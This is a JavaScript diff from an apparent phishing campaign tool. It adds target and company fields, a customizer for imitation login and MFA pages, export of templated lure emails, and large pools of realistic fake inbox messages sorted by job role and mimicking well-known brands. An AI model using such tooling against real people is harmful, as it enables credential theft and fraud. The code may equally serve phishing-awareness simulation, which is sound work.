+    if (!c || !c.loginPage || !c.loginPage.isDesign) return;
+    document.getElementById('lpc-use-btn').style.display = 'none';
+    openLoginCustomizer(c.loginPage.id, c.loginCustomizations || defaultLoginCustomizations());
+}
+
+// ── Download Email HTML ───────────────────────────────────────────────────────
+
+function downloadEmailHTML(templateId, campaignCtx) {
+    const data = getEmailForTemplate(templateId);
+    if (campaignCtx) {
+        if (campaignCtx.companyName) data.body = data.body.replace(/\{\{company\}\}/gi, escHtml(campaignCtx.companyName));
+        if (campaignCtx.targetName) data.body = data.body.replace(/\{\{target\}\}/gi, escHtml(campaignCtx.targetName));
+    }
+    const html = `<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><title>${escHtml(data.subject)}</title></head>
+<body style="font-family:Arial,sans-serif;font-size:14px;line-height:1.6;color:#333;max-width:600px;margin:0 auto;padding:20px;">
+${data.body}
+</body></html>`;
+    const blob = new Blob([html], { type: 'text/html' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = 'email-' + (templateId || 'template') + '.html';
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+}
+
 // Summary
 function renderSummary() {
     const lp  = wiz.loginPage;
@@ -2098,7 +2884,7 @@ function renderSummary() {
         `${escHtml(tpl.title)}` +
         (wiz.emailOverridden ? '<span class="overridden-badge">Overridden</span>' : '') +
         ` <span style="font-weight:400;color:var(--text2);font-size:12px">&mdash; ${escHtml(tpl.ref || tpl.category)}</span>` +
-        ` <button class="btn-preview-email" onclick="openEmailPreview('${escHtml(tpl.id)}')">Preview Email &rarr;</button>`;
+        ` <button class="btn-preview-email" onclick="openEmailPreview('${escHtml(tpl.id)}', {companyName:wiz.companyName,companyShort:wiz.companyShort,targetName:wiz.targetName,targetRole:wiz.targetRole})">Preview Email &rarr;</button>`;
 
     document.getElementById('sum-config').textContent = buildConfigText({
         name: wiz.name, approach: wiz.approach,
@@ -2117,9 +2903,14 @@ function saveCampaign() {
 
     const data = {
         name:            wiz.name,
+        companyName:     wiz.companyName,
+        companyShort:    wiz.companyShort,
+        targetName:      wiz.targetName,
+        targetRole:      wiz.targetRole,
         approach:        wiz.approach,
         selectedSet:     wiz.selectedSet ? { id: wiz.selectedSet.id, name: wiz.selectedSet.name } : null,
-        loginPage:       { id: lp.id, title: lp.title, file: lp.file, mfaFile: lp.mfaFile || 'mfa-page.html' },
+        loginPage:       { id: lp.id, title: lp.title, file: lp.file, mfaFile: lp.mfaFile || 'mfa-page.html', isDesign: lp.isDesign || false },
+        loginCustomizations: wiz.loginCustomizations || null,
         emailTemplate:   { id: tpl.id, title: tpl.title, category: tpl.category, ref: tpl.ref },
         loginOverridden: wiz.loginOverridden,
         emailOverridden: wiz.emailOverridden
@@ -2303,14 +3094,269 @@ function getEmailForTemplate(tplId) {
     };
 }
 
-// Email preview state
-const epState = { client: 'default', theme: 'light', templateId: null };
+// ── Role-based inbox email pools ─────────────────────────────────────────────
 
-function openEmailPreview(tplId) {
+const roleEmailPools = {
+IT: [
+    { sender: 'Jira', email: 'jira@{{domain}}.atlassian.net', subject: '[INFRA-2841] Server disk space critical on prod-db-03', preview: 'Alex Rivera changed status to In Progress. Priority: Critical. Disk usage at 94%', avatar: '#0052cc' },
+    { sender: 'AWS Notifications', email: 'no-reply@sns.amazonaws.com', subject: 'CloudWatch Alarm: prod-api-latency', preview: 'ALARM: "prod-api-latency" in US East (N. Virginia) has entered ALARM state', avatar: '#ff9900' },
+    { sender: 'GitHub', email: 'notifications@github.com', subject: '[{{companyShort}}/platform] PR #892: Fix race condition in auth middleware', preview: 'David Kim requested your review on this pull request. 3 files changed', avatar: '#333' },
+    { sender: 'PagerDuty', email: 'alerts@pagerduty.com', subject: 'TRIGGERED: High CPU on web-cluster-prod', preview: 'Incident #48291 triggered. Service: Production Web. CPU > 95% for 5 minutes', avatar: '#06ac38' },
+    { sender: 'ServiceNow', email: 'noreply@{{domain}}.service-now.com', subject: 'INC0084421 assigned to you: Outlook not syncing', preview: 'A new incident has been assigned to you. User: Karen Mitchell. Category: Email', avatar: '#81b5a1' },
+    { sender: '{{company}} IT Service Desk', email: 'servicedesk@{{domain}}', subject: 'Ticket #9102 Opened: "Computer won\'t start after update"', preview: 'New ticket from Lisa Park: My laptop shows a blue screen after the Windows update last night', avatar: '#6b7280' },
+    { sender: 'Microsoft 365', email: 'no-reply@microsoft.com', subject: 'Service Health: Exchange Online degradation resolved', preview: 'The issue affecting Exchange Online mail delivery has been resolved. Duration: 47 minutes', avatar: '#0078d4' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'New message from #sysadmin', preview: 'Mike T: Anyone else seeing intermittent DNS resolution failures on the east coast?', avatar: '#4a154b' },
+    { sender: 'Azure DevOps', email: 'azuredevops@{{domain}}', subject: 'Build #4521 failed: {{companyShort}}-api main branch', preview: 'Build pipeline failed at step "Unit Tests". 3 tests failed. View results', avatar: '#0078d4' },
+    { sender: 'Confluence', email: 'noreply@atlassian.net', subject: 'Updated: "Network Architecture Diagram 2025"', preview: 'Sarah Chen made changes to the Infrastructure space. 2 diagrams updated', avatar: '#0052cc' },
+    { sender: 'r/sysadmin', email: 'noreply@redditmail.com', subject: 'Trending: "PSA: Critical vulnerability in OpenSSH 9.x"', preview: 'r/sysadmin - 847 upvotes. CVE-2025-XXXX allows remote code execution. Patch immediately', avatar: '#ff4500' },
+    { sender: 'Stack Overflow', email: 'noreply@stackoverflow.com', subject: 'Your answer was accepted: "Docker container networking issue"', preview: 'Your answer to "Docker containers can\'t resolve internal DNS" was accepted and earned +15', avatar: '#f48024' },
+    { sender: 'Datadog', email: 'alerts@datadoghq.com', subject: 'Monitor Alert: Database connection pool exhausted', preview: 'prod-mysql-01: Active connections reached 95% of max_connections (190/200)', avatar: '#632ca6' },
+    { sender: 'CrowdStrike', email: 'alerts@crowdstrike.com', subject: 'Detection: Suspicious PowerShell activity on WS-0847', preview: 'Falcon detected potentially malicious PowerShell execution. Workstation: WS-0847', avatar: '#e01e5a' },
+    { sender: 'Patch Tuesday', email: 'windowsupdate@microsoft.com', subject: 'March 2025 Security Updates Available', preview: '14 Critical, 38 Important updates available for your managed devices. 3 zero-day patches', avatar: '#0078d4' },
+    { sender: 'SolarWinds', email: 'alerts@solarwinds.com', subject: 'Node Down: switch-floor3-bldgA', preview: 'Network node switch-floor3-bldgA has been unreachable for 12 minutes. Last response: ICMP timeout', avatar: '#f7941d' },
+    { sender: 'VMware', email: 'noreply@vmware.com', subject: 'vCenter Alert: ESXi host memory critical', preview: 'Host esxi-prod-04 memory usage at 97%. Running VMs may be affected. Consider vMotion', avatar: '#696969' },
+    { sender: 'Jennifer Walsh', email: 'jwalsh@{{domain}}', subject: 'Re: New hire laptop setup', preview: 'Hey, the new marketing hire starts Monday. Can we get a MacBook Pro set up with the standard', avatar: '#7c3aed' },
+    { sender: 'Splunk', email: 'alerts@splunk.com', subject: 'Alert: Failed login attempts spike detected', preview: '247 failed login attempts in the last hour from IP range 185.xx.xx.xx. Threshold: 50/hr', avatar: '#65a637' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: Change Advisory Board tomorrow at 10 AM', preview: 'CAB meeting to review 3 pending changes: firewall rule update, SSL cert rotation, DB migration', avatar: '#4285f4' },
+    { sender: 'Mark Thompson', email: 'mthompson@{{domain}}', subject: 'VPN is super slow today', preview: 'Hey, is it just me or is the VPN barely usable? I can barely load SharePoint pages', avatar: '#059669' },
+    { sender: 'Okta', email: 'noreply@okta.com', subject: 'New device enrolled: iPhone 15 Pro', preview: '{{firstName}}, a new device was enrolled to your Okta account. If this wasn\'t you, contact IT', avatar: '#007dc1' },
+    { sender: 'Ubuntu Security', email: 'noreply@canonical.com', subject: 'USN-6782-1: Linux kernel vulnerabilities', preview: 'Several security vulnerabilities have been discovered in the Linux kernel. apt upgrade recommended', avatar: '#e95420' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Cloud Recording Available: Incident Post-Mortem', preview: 'Your cloud recording is now available. Topic: Outage Post-Mortem March 12th', avatar: '#2d8cff' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'Printer on 4th floor is jammed again', preview: 'Hi IT, the HP LaserJet on 4th floor is showing paper jam error but I cleared everything', avatar: '#ec4899' },
+    { sender: 'Fortinet', email: 'alerts@fortigate.{{domain}}', subject: 'IPS Alert: SQL injection attempt blocked', preview: 'FortiGate blocked 14 SQL injection attempts from 203.xx.xx.xx targeting /api/auth endpoint', avatar: '#da291c' },
+    { sender: 'Docker Hub', email: 'noreply@docker.com', subject: 'Vulnerability scan: 3 critical CVEs in node:18-alpine', preview: 'Your image {{companyShort}}/api-server:latest has 3 critical and 7 high vulnerabilities', avatar: '#2496ed' },
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'David Kim mentioned you in IT-Support', preview: '@you can we get a shared mailbox set up for the new compliance team?', avatar: '#6264a7' },
+    { sender: 'Nagios', email: 'nagios@{{domain}}', subject: 'WARNING: HTTPS certificate expires in 7 days', preview: 'SSL certificate for portal.{{domain}} expires on Mar 23. Renew to avoid service disruption', avatar: '#242424' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your order has shipped: USB-C Docking Station', preview: 'Your Amazon Business order containing 5x USB-C Docking Station has shipped. Arriving Thursday', avatar: '#ff9900' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: 'You appeared in 23 searches this week', preview: 'See who viewed your profile and other insights about your professional network', avatar: '#0a66c2' },
+    { sender: 'Karen Mitchell', email: 'kmitchell@{{domain}}', subject: 'Can you add me to the SharePoint admin group?', preview: 'Hi, I need to update some pages in the HR SharePoint site but I don\'t have edit permissions', avatar: '#f59e0b' },
+    { sender: 'Terraform Cloud', email: 'noreply@hashicorp.com', subject: 'Run failed: {{companyShort}}-infra/production', preview: 'Plan errored: Error creating AWS instance — insufficient capacity in us-east-1b', avatar: '#7b42bc' },
+    { sender: 'DocuSign', email: 'dse@docusign.net', subject: 'Please sign: IT Equipment Lease Agreement', preview: 'Mark Thompson sent you a document to review and sign. Equipment Lease Q2 2025', avatar: '#ff5722' },
+],
+Executive: [
+    { sender: 'Board Secretary', email: 'boardsecretary@{{domain}}', subject: 'Board Meeting Materials — March 28', preview: 'Attached are the board package materials for the upcoming quarterly meeting. Please review', avatar: '#1a1a6c' },
+    { sender: 'Sarah Chen (CFO)', email: 'schen@{{domain}}', subject: 'Re: Q4 Earnings Preview', preview: 'Revenue came in at $48.2M, beating guidance by 3.1%. EBITDA margin improved to 22.4%', avatar: '#7c3aed' },
+    { sender: 'Goldman Sachs', email: 'analyst@gs.com', subject: '{{company}} — Initiating Coverage at Overweight', preview: 'We are initiating coverage of {{company}} with an Overweight rating and $85 PT', avatar: '#003087' },
+    { sender: 'Executive Assistant', email: 'ea@{{domain}}', subject: 'Tomorrow\'s Schedule Update', preview: '8:30 Board prep call, 10:00 Investor meeting (Fidelity), 12:00 Lunch w/ Mayor, 2:00 All-Hands', avatar: '#ec4899' },
+    { sender: 'Mark Thompson (COO)', email: 'mthompson@{{domain}}', subject: 'Org restructure proposal — confidential', preview: 'Attached is the draft org chart for the proposed restructuring. Key changes: merging Sales', avatar: '#059669' },
+    { sender: 'Investor Relations', email: 'ir@{{domain}}', subject: 'Shareholder Q&A prep for annual meeting', preview: 'Here are the anticipated shareholder questions and proposed responses for next week', avatar: '#0078d4' },
+    { sender: 'McKinsey & Company', email: 'engagement@mckinsey.com', subject: 'Strategic Review — Phase 2 Deliverables', preview: 'Please find attached the Phase 2 strategic review deliverables including market analysis', avatar: '#1f3c88' },
+    { sender: 'Karen Mitchell (CHRO)', email: 'kmitchell@{{domain}}', subject: 'Executive Compensation Committee Update', preview: 'The comp committee has finalized the equity refresh proposal. Summary attached for your review', avatar: '#f59e0b' },
+    { sender: 'DocuSign', email: 'dse@docusign.net', subject: 'Please sign: Merger Agreement — Confidential', preview: 'Legal has prepared the final merger agreement documents. Signature required by March 20', avatar: '#ff5722' },
+    { sender: 'Bloomberg', email: 'alerts@bloomberg.com', subject: 'Market Alert: Sector peers reporting strong Q1', preview: 'Key competitor XYZ Corp reported Q1 revenue up 18% YoY. Your sector index +2.4% today', avatar: '#ff6600' },
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'Rachel Green mentioned you in Leadership', preview: '@you the talent acquisition numbers look strong. Can we discuss the VP of Engineering hire?', avatar: '#6264a7' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: Strategy Offsite — Ritz Carlton, March 25-26', preview: 'Two-day leadership offsite. Agenda: M&A pipeline, product roadmap, international expansion', avatar: '#4285f4' },
+    { sender: 'Deloitte', email: 'audit@deloitte.com', subject: 'Annual Audit — Management Representation Letter', preview: 'Attached is the management representation letter for your review and signature ahead of filing', avatar: '#86bc25' },
+    { sender: 'Jennifer Walsh (CMO)', email: 'jwalsh@{{domain}}', subject: 'Brand refresh presentation — ready for review', preview: 'The agency delivered the final brand refresh concepts. I\'d love your input before the board', avatar: '#7c3aed' },
+    { sender: 'Wall Street Journal', email: 'alerts@wsj.com', subject: 'Mentioned: {{company}} in "Tech Firms Poised for Growth"', preview: '{{company}} was highlighted among firms positioned for strong 2025 growth driven by AI', avatar: '#0080c3' },
+    { sender: 'SEC Filing Alert', email: 'alerts@sec.gov', subject: 'Form 10-K filing confirmation', preview: 'Your annual report filing has been received and is being processed. Filing date: March 15', avatar: '#003366' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: 'Forbes featured your post on leadership', preview: 'Your article "Building Resilient Teams" was picked up by Forbes. 12,400 views in 24 hours', avatar: '#0a66c2' },
+    { sender: 'David Kim (CTO)', email: 'dkim@{{domain}}', subject: 'AI roadmap draft — needs your sign-off', preview: 'Here\'s the updated AI integration roadmap. Main investment areas: predictive analytics, LLM', avatar: '#059669' },
+    { sender: 'Private Equity Weekly', email: 'digest@peweekly.com', subject: 'Deal Flow: 3 acquisition targets matching your criteria', preview: 'Based on your parameters: ARR >$20M, SaaS, healthcare vertical. Three matches this week', avatar: '#333' },
+    { sender: 'Gartner', email: 'research@gartner.com', subject: '{{company}} positioned in Leaders quadrant', preview: 'Congratulations — {{company}} has been positioned in the Leaders quadrant of the 2025 Magic', avatar: '#0073b7' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Recording: Quarterly Business Review', preview: 'Your cloud recording is now available. Topic: Q4 2024 QBR with Leadership Team', avatar: '#2d8cff' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your package has been delivered', preview: 'Your Amazon order has been delivered. Signed by reception desk', avatar: '#ff9900' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'DM from Sarah Chen', preview: 'Sarah: Hey, do you have 5 min? The board wants an update on the European expansion timeline', avatar: '#4a154b' },
+    { sender: 'KPMG', email: 'advisory@kpmg.com', subject: 'Tax planning strategies — 2025 outlook', preview: 'Based on the proposed regulatory changes, we recommend revisiting the international tax structure', avatar: '#00338d' },
+    { sender: 'Cision PR', email: 'alerts@cision.com', subject: 'Media monitoring: 8 new mentions of {{company}}', preview: 'TechCrunch, Reuters, CNBC and 5 others mentioned {{company}} in the last 24 hours', avatar: '#2f80ed' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'Lunch with Senator Williams confirmed', preview: 'The senator\'s office confirmed lunch on Thursday at The Capital Grille. Topics: tech regulation', avatar: '#ec4899' },
+],
+Sales: [
+    { sender: 'Salesforce', email: 'noreply@salesforce.com', subject: 'Lead Alert: Enterprise — {{company}} interest from Verizon', preview: 'New inbound lead: Mike Harrison, VP of Procurement at Verizon. Downloaded enterprise whitepaper', avatar: '#00a1e0' },
+    { sender: 'HubSpot', email: 'notifications@hubspot.com', subject: 'Deal Alert: Acme Corp moved to Negotiation stage', preview: 'Deal "Acme Corp - Enterprise License" ($245,000) was moved to Negotiation by you', avatar: '#ff7a59' },
+    { sender: 'Gong', email: 'digest@gong.io', subject: 'Call Recording: Discovery call with Pinnacle Health', preview: 'Your 42-minute call has been processed. Key topics: budget timeline, decision makers, competitor', avatar: '#7c5cfc' },
+    { sender: 'Mark Thompson', email: 'mthompson@{{domain}}', subject: 'Re: RFP Response — City of Portland', preview: 'Great draft. A few comments on the pricing section — can we offer a 3-year discount tier?', avatar: '#059669' },
+    { sender: 'Outreach', email: 'notifications@outreach.io', subject: 'Sequence completed: 14 replies from "Q1 Enterprise Push"', preview: 'Your sequence "Q1 Enterprise Push" completed. 14 replies, 3 meetings booked, 87 no response', avatar: '#5951ff' },
+    { sender: 'LinkedIn Sales Navigator', email: 'inmail@linkedin.com', subject: 'InMail reply from Jessica Torres (VP, Nike)', preview: 'Jessica Torres replied to your InMail: "Thanks for reaching out. Let\'s set up a call next week"', avatar: '#0a66c2' },
+    { sender: 'Clari', email: 'alerts@clari.com', subject: 'Forecast Alert: Q1 pipeline at risk — $1.2M gap', preview: 'Your Q1 forecast shows a $1.2M gap to quota. 3 deals flagged as at-risk. Review recommended', avatar: '#ff6b35' },
+    { sender: 'Jennifer Walsh', email: 'jwalsh@{{domain}}', subject: 'Customer success story — great for prospects', preview: 'Just published the Meridian Corp case study. 340% ROI in 6 months. Perfect for your Verizon pitch', avatar: '#7c3aed' },
+    { sender: 'Chorus.ai', email: 'digest@chorus.ai', subject: 'Competitive intel: Competitor mentioned in 4 calls this week', preview: 'Competitor "TechRival" was mentioned in 4 of your team\'s calls. Key objection: pricing', avatar: '#4a90d9' },
+    { sender: 'DocuSign', email: 'dse@docusign.net', subject: 'Completed: Master Service Agreement — BrightPath Inc', preview: 'All parties have signed. BrightPath Inc MSA fully executed. Deal value: $180,000', avatar: '#ff5722' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Recording: Product Demo — Delta Systems', preview: 'Your cloud recording is now available. Topic: {{company}} Platform Demo for Delta Systems', avatar: '#2d8cff' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: QBR with VP of Sales tomorrow at 9 AM', preview: 'Quarterly Business Review. Prep: pipeline summary, forecast update, top 10 deals review', avatar: '#4285f4' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'New message from #sales-wins', preview: 'Sarah C: Just closed BrightPath! $180K ARR 🎉 Biggest deal of Q1 so far', avatar: '#4a154b' },
+    { sender: 'ZoomInfo', email: 'alerts@zoominfo.com', subject: 'Intent Signal: 3 accounts showing buying signals', preview: 'High intent detected: Dell Technologies, Anthem Health, FedEx. All researching your category', avatar: '#6200ea' },
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'Rachel Green mentioned you in Sales-Team', preview: '@you congrats on the BrightPath close! Can you share your deck with the team?', avatar: '#6264a7' },
+    { sender: 'Stripe', email: 'receipts@stripe.com', subject: 'Payment received: $45,000 from NovaTech Solutions', preview: 'Invoice #INV-2025-0847 has been paid. Amount: $45,000.00. Payment method: ACH transfer', avatar: '#6772e5' },
+    { sender: 'Karen Mitchell', email: 'kmitchell@{{domain}}', subject: 'Commission statement — February', preview: 'Your February commission statement is ready. Base: $8,500 + Commission: $12,340 = $20,840', avatar: '#f59e0b' },
+    { sender: 'Salesforce', email: 'noreply@salesforce.com', subject: 'Dashboard: Weekly Pipeline Report', preview: 'Your weekly pipeline snapshot: Open pipeline $2.4M, Weighted $1.1M, Closed Won MTD $245K', avatar: '#00a1e0' },
+    { sender: 'DealHub', email: 'notifications@dealhub.io', subject: 'Quote viewed: Pinnacle Health — Enterprise Plan', preview: 'Your quote for Pinnacle Health ($320,000/yr) was viewed 3 times today by 2 unique visitors', avatar: '#3f51b5' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'Client dinner tonight — table at Ruth\'s Chris 7 PM', preview: 'Confirmed for 4: you, me, Mike Harrison (Verizon), and his VP. Don\'t forget the product deck', avatar: '#ec4899' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your package has been delivered', preview: 'Your Amazon order containing business cards (500ct) has been delivered', avatar: '#ff9900' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: 'Jessica Torres endorsed you for "Enterprise Sales"', preview: 'Jessica Torres, VP of Procurement at Nike, endorsed you for Enterprise Sales', avatar: '#0a66c2' },
+    { sender: 'Confluence', email: 'noreply@atlassian.net', subject: 'Updated: "Competitor Battle Cards — Q1 2025"', preview: 'Product Marketing updated the competitive intelligence battle cards. 3 new competitor entries', avatar: '#0052cc' },
+    { sender: 'Calendly', email: 'notifications@calendly.com', subject: 'New meeting scheduled: Mike Harrison — Verizon', preview: 'Mike Harrison booked a 45-min "Solution Deep-Dive" on Thursday March 20 at 2:00 PM ET', avatar: '#006bff' },
+    { sender: 'David Kim', email: 'dkim@{{domain}}', subject: 'Product update for your Verizon pitch', preview: 'FYI — we just shipped the API v3 features that Verizon asked about. Updated docs attached', avatar: '#059669' },
+],
+Graphics: [
+    { sender: 'Adobe Creative Cloud', email: 'noreply@adobe.com', subject: 'Your Adobe CC subscription has been renewed', preview: 'Your Creative Cloud All Apps plan has been renewed. Next billing date: April 15, 2025', avatar: '#ff0000' },
+    { sender: 'Figma', email: 'notifications@figma.com', subject: 'Sarah Chen commented on "Homepage Redesign v3"', preview: '"Love the hero section but the CTA button needs more contrast against the background"', avatar: '#a259ff' },
+    { sender: 'Canva', email: 'noreply@canva.com', subject: 'Your design "Q1 Social Media Kit" is ready', preview: 'Your design has been exported in PNG, PDF, and SVG formats. Download now', avatar: '#00c4cc' },
+    { sender: 'Jennifer Walsh (Marketing)', email: 'jwalsh@{{domain}}', subject: 'Urgent: Trade show booth graphics needed by Friday', preview: 'We need the booth backdrop (10x8ft), banner stands (2), and table runner designs by EOD Friday', avatar: '#7c3aed' },
+    { sender: 'Dribbble', email: 'notifications@dribbble.com', subject: 'Your shot "{{company}} Brand Refresh" got 142 likes', preview: 'Your design is trending! 142 likes, 23 saves, and 8 new followers in the last 24 hours', avatar: '#ea4c89' },
+    { sender: 'Mark Thompson', email: 'mthompson@{{domain}}', subject: 'Re: Annual report design — CEO feedback', preview: 'CEO loved the layout but wants the financial charts to be more visually impactful. Can we use', avatar: '#059669' },
+    { sender: 'Shutterstock', email: 'noreply@shutterstock.com', subject: 'Your download: 5 images licensed', preview: 'You\'ve downloaded 5 images from your {{company}} Enterprise plan. 245 downloads remaining', avatar: '#ee2d24' },
+    { sender: 'InDesign Cloud', email: 'noreply@adobe.com', subject: 'File synced: {{company}}_BrandGuide_v4.indd', preview: 'Your InDesign file has been synced to Creative Cloud. Last modified: 2 hours ago', avatar: '#ff3366' },
+    { sender: 'Behance', email: 'noreply@behance.net', subject: 'Featured: Your project "{{company}} Brand Identity"', preview: 'Congratulations! Your project was selected for the Behance Graphic Design gallery', avatar: '#1769ff' },
+    { sender: 'Print Vendor', email: 'orders@printco.com', subject: 'Proof ready for approval: Business card order #8847', preview: 'Your proof is ready for review. 500 business cards, matte finish, spot UV logo. Approve by Wed', avatar: '#4a5568' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'New message from #design-reviews', preview: 'Alex R: Can someone review the new icon set? I updated the Figma file with 24 new icons', avatar: '#4a154b' },
+    { sender: 'Google Fonts', email: 'noreply@google.com', subject: 'Font update: Inter variable font v4.0 released', preview: 'Inter, used in your project "{{company}} Design System", has a new version available', avatar: '#4285f4' },
+    { sender: 'Karen Mitchell (HR)', email: 'kmitchell@{{domain}}', subject: 'New employee headshots — need retouching', preview: 'We have 12 new headshots from last week\'s photo day. Can you retouch and resize for the website?', avatar: '#f59e0b' },
+    { sender: 'Photoshop CC', email: 'noreply@adobe.com', subject: 'New AI features available in Photoshop 2025', preview: 'Generative Fill improvements, neural filters update, and new color grading tools now available', avatar: '#31a8ff' },
+    { sender: 'Microsoft Teams', email: 'noreply@teams.microsoft.com', subject: 'Jennifer Walsh mentioned you in Marketing', preview: '@you can you resize the LinkedIn banner? It\'s getting cropped on mobile. Current: 1584x396', avatar: '#6264a7' },
+    { sender: 'Pantone', email: 'connect@pantone.com', subject: 'Color of the Year 2025 resources available', preview: 'Download free swatches, palettes, and design inspiration for Mocha Mousse (PANTONE 17-1230)', avatar: '#000' },
+    { sender: 'Zoom', email: 'no-reply@zoom.us', subject: 'Recording: Brand Review Meeting', preview: 'Your cloud recording is now available. Topic: {{company}} Brand Refresh Review with Stakeholders', avatar: '#2d8cff' },
+    { sender: 'Rachel Green', email: 'rgreen@{{domain}}', subject: 'Social media templates — Instagram Stories', preview: 'Can you create 5 IG story templates? We need: product spotlight, quote, BTS, testimonial, CTA', avatar: '#ec4899' },
+    { sender: 'Unsplash', email: 'noreply@unsplash.com', subject: 'Your photo was featured in "Business & Work"', preview: 'Your photo of the {{company}} office was featured in the Business & Work collection. 2.3K views', avatar: '#111' },
+    { sender: 'WeTransfer', email: 'noreply@wetransfer.com', subject: 'Download ready: Final_Brochure_Print.pdf (248 MB)', preview: 'The print vendor sent you the final brochure proofs. 16 pages, CMYK, 300dpi. Download expires in 7 days', avatar: '#409fff' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: Design Sprint kickoff tomorrow at 10 AM', preview: 'Design Sprint for the mobile app redesign. Participants: UX team, Product, Engineering leads', avatar: '#4285f4' },
+    { sender: 'After Effects CC', email: 'noreply@adobe.com', subject: 'Render complete: {{company}}_ProductVideo_Final.mp4', preview: 'Your composition "Product Launch Video" has finished rendering. Duration: 2:34, 4K resolution', avatar: '#9999ff' },
+    { sender: 'Amazon', email: 'shipment-tracking@amazon.com', subject: 'Your order has shipped: Wacom Intuos Pro tablet', preview: 'Your Amazon order containing Wacom Intuos Pro Medium has shipped. Arriving Wednesday', avatar: '#ff9900' },
+    { sender: 'LinkedIn', email: 'notifications@linkedin.com', subject: '5 people viewed your portfolio this week', preview: 'Creative Directors at Nike, Spotify, and 3 others viewed your portfolio', avatar: '#0a66c2' },
+    { sender: 'David Kim', email: 'dkim@{{domain}}', subject: 'App icon design — need 3 options by Thursday', preview: 'We\'re launching the new mobile app next month. Can you create 3 icon concepts? Guidelines attached', avatar: '#059669' },
+],
+Finance: [
+    { sender: 'QuickBooks', email: 'noreply@intuit.com', subject: 'Invoice #INV-2847 overdue: BrightPath Inc — $45,000', preview: 'Invoice #INV-2847 is 15 days past due. Amount: $45,000.00. Original due date: March 1', avatar: '#2ca01c' },
+    { sender: 'SAP Concur', email: 'noreply@concur.com', subject: '12 expense reports pending your approval', preview: 'You have 12 expense reports awaiting approval. Total: $34,721.50. Oldest submitted 5 days ago', avatar: '#0070f2' },
+    { sender: 'Mark Thompson (COO)', email: 'mthompson@{{domain}}', subject: 'Re: Q1 Budget variance analysis', preview: 'Marketing is 14% over budget due to the unplanned trade show. Can you prepare a reforecast?', avatar: '#059669' },
+    { sender: 'Bank of America', email: 'alerts@bankofamerica.com', subject: 'Wire Transfer Received: $1,250,000.00', preview: 'A wire transfer of $1,250,000.00 has been received in your {{company}} operating account', avatar: '#012169' },
+    { sender: 'ADP', email: 'noreply@adp.com', subject: 'Payroll processing complete — March 15', preview: 'Bi-weekly payroll for 347 employees has been processed. Total: $892,451.23. Next run: March 29', avatar: '#d0271d' },
+    { sender: 'Deloitte', email: 'audit@deloitte.com', subject: 'Audit fieldwork — additional documentation needed', preview: 'Please provide the following: revenue recognition schedules, lease agreements, and intercompany', avatar: '#86bc25' },
+    { sender: 'IRS e-File', email: 'noreply@irs.gov', subject: 'Form 941 filing accepted — Q4 2024', preview: 'Your Employer\'s Quarterly Federal Tax Return for Q4 2024 has been accepted. Confirmation #847291', avatar: '#003366' },
+    { sender: 'Jennifer Walsh', email: 'jwalsh@{{domain}}', subject: 'Marketing budget request — Q2', preview: 'Requesting $175K for Q2 marketing. Breakdown: Digital ads $85K, events $50K, content $40K', avatar: '#7c3aed' },
+    { sender: 'Stripe', email: 'receipts@stripe.com', subject: 'Daily payout: $28,450.00 to {{company}} operating', preview: 'Your daily Stripe payout of $28,450.00 has been initiated. Expected arrival: March 17', avatar: '#6772e5' },
+    { sender: 'Microsoft Excel', email: 'noreply@office365.com', subject: 'Shared: "FY2025 Financial Model v6.xlsx"', preview: 'Sarah Chen shared a workbook with you. 42 sheets, macro-enabled. Last modified 2 hours ago', avatar: '#217346' },
+    { sender: 'NetSuite', email: 'alerts@netsuite.com', subject: 'Month-end close checklist — 8 items remaining', preview: 'March close: 8 of 23 items remaining. Overdue: Inventory reconciliation, Deferred revenue roll', avatar: '#1a3c5e' },
+    { sender: 'DocuSign', email: 'dse@docusign.net', subject: 'Please sign: Vendor Agreement — DataStream Inc', preview: 'AP team sent a new vendor agreement for your signature. Annual contract value: $96,000', avatar: '#ff5722' },
+    { sender: 'Bloomberg Terminal', email: 'alerts@bloomberg.com', subject: 'Market close: S&P +1.2%, Treasury yields stable', preview: 'S&P 500: 5,284 (+1.2%). 10Y Treasury: 4.31%. USD/EUR: 1.0847. Oil: $78.42', avatar: '#ff6600' },
+    { sender: 'Slack', email: 'notification@slack.com', subject: 'New message from #finance-team', preview: 'Alex: The Q1 close schedule is posted. Key dates: soft close Mar 28, hard close Apr 4', avatar: '#4a154b' },
+    { sender: 'Google Calendar', email: 'calendar-notification@google.com', subject: 'Reminder: Audit Committee call tomorrow at 2 PM', preview: 'Quarterly Audit Committee meeting. Agenda: internal controls update, audit progress, risk assessment', avatar: '#4285f4' },
